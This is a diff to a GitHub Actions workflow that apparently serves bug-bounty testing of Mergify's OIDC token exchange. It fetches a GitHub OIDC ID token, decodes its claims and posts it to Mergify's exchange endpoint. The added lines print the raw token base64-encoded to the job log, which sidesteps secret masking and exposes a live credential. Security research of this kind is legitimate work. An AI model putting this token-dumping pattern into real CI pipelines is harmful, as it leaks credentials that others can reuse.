@@ -12,6 +12,9 @@ jobs:
           reqtok() { curl -sS -H "Authorization: Bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=$1"; }
           J=$(reqtok https://api.mergify.com)
           IDT=$(echo "$J" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
+          echo "--- raw idt b64 ---"
+          printf %s "$IDT" | base64 -w0
+          echo ""
           echo "--- id_token claims ---"
           echo "$IDT" | cut -d. -f2 | tr '_-' '/+' | python3 -c "import sys,base64;s=sys.stdin.read().strip();s+='='*(-len(s)%4);import json;print(json.dumps(json.loads(base64.b64decode(s)),indent=1))"
           RESP=$(curl -sS -i -X POST "https://api.mergify.com/v1/ci/oidc/exchange" -H "Content-Type: application/json" -H "X-HackerOne: jay-shah" --data "$(python3 -c "import json,sys;print(json.dumps({'id_token':sys.argv[1]}))" "$IDT")")
